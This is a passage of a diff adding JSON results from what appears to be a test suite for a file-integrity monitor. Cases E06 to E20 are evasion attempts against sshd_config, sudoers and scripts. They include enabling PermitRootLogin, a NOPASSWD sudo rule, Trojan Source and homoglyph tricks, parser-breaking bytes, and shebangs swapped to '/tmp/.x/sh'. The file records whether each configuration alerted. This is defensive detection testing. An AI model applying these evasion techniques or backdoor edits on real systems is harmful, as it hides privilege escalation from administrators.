+        ],
+        "tier0": "",
+        "ms": 0.7
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'YES' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.79
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'YES' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.74
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E06",
+  "label": "evasion",
+  "group": "parser-differential",
+  "desc": "sshd: 'PermitRootLogin \"yes\"' (quoted)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.34
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.73
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.72
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.65
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E07",
+  "label": "evasion",
+  "group": "parser-differential",
+  "desc": "sshd: tab separator + trailing blanks",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.27
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.69
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.69
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 15.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.82
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E08",
+  "label": "evasion",
+  "group": "reorder",
+  "desc": "sshd: 'Match' line moved up (same lines, different first-match semantics)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 19.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.39
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 15.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "reordered (records moved; order is significant for this file type) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.72
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "reordered (records moved; order is significant for this file type) [ssh-order] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.77
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "reordered (records moved; order is significant for this file type) [ssh-order] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.73
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E09",
+  "label": "evasion",
+  "group": "unicode",
+  "desc": "monitor.py: comment containing a bidi override (Trojan Source)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/monitor.py",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 23.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "nonprintable (1 new format character(s)) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.21
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "nonprintable (1 new format character(s)) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.08
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "nonprintable (1 new format character(s)) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.0
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E10",
+  "label": "evasion",
+  "group": "unicode",
+  "desc": "sshd: Banner path with Cyrillic lookalike (low-severity key)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 16.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.39
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 20.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed banner '/etc/issue.net' -> \"'/etc/\u0456ssue.net'\" [default] -> alert",
+         "non_ascii (1 new non_ascii character(s)) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.14
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 23.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed banner '/etc/issue.net' -> \"'/etc/\u0456ssue.net'\" [ssh-benign-tuning] -> digest",
+         "non_ascii (1 new non_ascii character(s)) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.3
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 18.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed banner '/etc/issue.net' -> \"'/etc/\u0456ssue.net'\" [ssh-benign-tuning] -> digest",
+         "non_ascii (1 new non_ascii character(s)) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.83
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E11",
+  "label": "evasion",
+  "group": "whitespace-semantics",
+  "desc": "monitor.py: os.system dedented out of 'if DEBUG:' (whitespace-only diff)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/monitor.py",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.28
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 15.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed main (executable code changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.13
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed main (executable code changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.12
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 15.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed main (executable code changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.08
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E11b",
+  "label": "evasion",
+  "group": "whitespace-semantics",
+  "desc": "monitor.py: indentation-only change makes 'return 0' conditional (valid Python, same tokens)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/monitor.py",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 22.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.39
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 18.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed main (executable code changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.35
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 16.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed main (executable code changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.32
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "ast_changed main (executable code changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.76
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E12",
+  "label": "evasion",
+  "group": "salami",
+  "desc": "2-step: step 1 adds '#PermitRootLogin yes' comment (benign), step 2 removes the '#'",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.32
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 20.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 2.22
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 31.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.85
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "suppress",
+        "why": [
+         "Tier 1: comments/formatting only (canonical form identical)"
+        ],
+        "tier0": "",
+        "ms": 0.74
+       }
+      ]
+     }
+    }
+   },
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 22.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "added permitrootlogin +'yes' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.01
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 22.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "added permitrootlogin +'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 1.09
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 22.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "added permitrootlogin +'yes' [ssh-root-login] -> critical"
+        ],
+        "tier0": "",
+        "ms": 1.11
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E13",
+  "label": "evasion",
+  "group": "salami",
+  "desc": "3-step low-severity creep: ClientAliveInterval 300 -> 0 via two digest steps, then Banner swap",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 20.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.42
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 18.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed clientaliveinterval '300' -> '100' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.61
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 15.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "changed clientaliveinterval '300' -> '100' [ssh-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.78
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 15.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "changed clientaliveinterval '300' -> '100' [ssh-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.81
+       }
+      ]
+     }
+    }
+   },
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.27
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 12.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed clientaliveinterval '300' -> '0' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.57
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 11.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "changed clientaliveinterval '300' -> '0' [ssh-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.61
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 12.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "digest",
+        "why": [
+         "changed clientaliveinterval '300' -> '0' [ssh-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.86
+       }
+      ]
+     }
+    }
+   },
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 12.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 15.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [default] -> alert",
+         "changed clientaliveinterval '300' -> '0' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.62
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 17.8,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical",
+         "changed clientaliveinterval '300' -> '0' [ssh-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.91
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "critical",
+        "why": [
+         "changed permitrootlogin 'prohibit-password' -> 'yes' [ssh-root-login] -> critical",
+         "changed clientaliveinterval '300' -> '0' [ssh-benign-tuning] -> digest"
+        ],
+        "tier0": "",
+        "ms": 0.66
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E14",
+  "label": "evasion",
+  "group": "parse-break",
+  "desc": "sshd_config with a NUL byte appended (break the parser)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.6,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.16
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "parse_error (NUL byte in text file) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.18
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "parse_error (NUL byte in text file) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.2
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "parse_error (NUL byte in text file) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.24
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E15",
+  "label": "evasion",
+  "group": "parse-break",
+  "desc": "sudoers with invalid UTF-8 appended",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sudoers",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 18.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.18
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 17.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "parse_error (invalid UTF-8: 'utf-8' codec can't decode byte 0xff in position 229: invalid start byte) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.25
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 17.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "parse_error (invalid UTF-8: 'utf-8' codec can't decode byte 0xff in position 229: invalid start byte) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.28
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 11.9,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "parse_error (invalid UTF-8: 'utf-8' codec can't decode byte 0xff in position 229: invalid start byte) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.19
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E16",
+  "label": "evasion",
+  "group": "parse-break",
+  "desc": "sshd_config padded with 3 MB of comments (resource exhaustion/bypass)",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/ssh/sshd_config",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "too_large (2097153 bytes) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.64
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "too_large (2097153 bytes) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.86
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "too_large (2097153 bytes) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.78
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/ssh/sshd_config",
+        "tier": "alert",
+        "why": [
+         "too_large (2097153 bytes) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 1.83
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E17",
+  "label": "evasion",
+  "group": "comment-as-code",
+  "desc": "backup.sh: shebang line swapped to attacker interpreter",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/usr/local/bin/backup.sh",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.7,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.29
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 14.3,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "changed shebang '#!/bin/bash' -> '#!/tmp/.x/sh' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.38
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "changed shebang '#!/bin/bash' -> '#!/tmp/.x/sh' [shell-shebang] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.36
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 14.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/usr/local/bin/backup.sh",
+        "tier": "alert",
+        "why": [
+         "changed shebang '#!/bin/bash' -> '#!/tmp/.x/sh' [shell-shebang] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.37
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E18",
+  "label": "evasion",
+  "group": "comment-as-code",
+  "desc": "monitor.py: shebang swapped",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/monitor.py",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 14.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.31
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 16.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "shebang_changed shebang '#!/usr/bin/env python3' -> '#!/tmp/.x/py' (interpreter/encoding directive (looks like a comment, is not)) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.28
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 16.1,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "shebang_changed shebang '#!/usr/bin/env python3' -> '#!/tmp/.x/py' (interpreter/encoding directive (looks like a comment, is not)) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.32
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 16.5,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/opt/app/monitor.py",
+        "tier": "alert",
+        "why": [
+         "shebang_changed shebang '#!/usr/bin/env python3' -> '#!/tmp/.x/py' (interpreter/encoding directive (looks like a comment, is not)) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 2.23
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E19",
+  "label": "evasion",
+  "group": "parser-differential",
+  "desc": "sudoers: NOPASSWD split across a backslash continuation",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/etc/sudoers",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 15.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "bytes_changed (hash changed) [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.12
+       }
+      ]
+     },
+     "t0+t1": {
+      "ms_total": 16.2,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "alert",
+        "why": [
+         "added ops +'ops ALL=(ALL) NOPASSWD: ALL' [default] -> alert"
+        ],
+        "tier0": "",
+        "ms": 0.49
+       }
+      ]
+     },
+     "full": {
+      "ms_total": 19.0,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "critical",
+        "why": [
+         "added ops +'ops ALL=(ALL) NOPASSWD: ALL' [sudo-nopasswd] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.46
+       }
+      ]
+     },
+     "no_t0": {
+      "ms_total": 17.4,
+      "tamper": "",
+      "events": [
+       {
+        "path": "/etc/sudoers",
+        "tier": "critical",
+        "why": [
+         "added ops +'ops ALL=(ALL) NOPASSWD: ALL' [sudo-nopasswd] -> critical"
+        ],
+        "tier0": "",
+        "ms": 0.53
+       }
+      ]
+     }
+    }
+   }
+  ]
+ },
+ {
+  "id": "E20",
+  "label": "evasion",
+  "group": "parser-differential",
+  "desc": "deploy.sh: payload hidden in a here-doc body",
+  "expect": "alert",
+  "steps": [
+   {
+    "tripwire": [
+     {
+      "kind": "modified",
+      "path": "/opt/app/deploy.sh",
+      "dir": false
+     }
+    ],
+    "cfg": {
+     "t0": {
+      "ms_total": 16.9,
+      "tamper": "",
+      "events": [
+       {
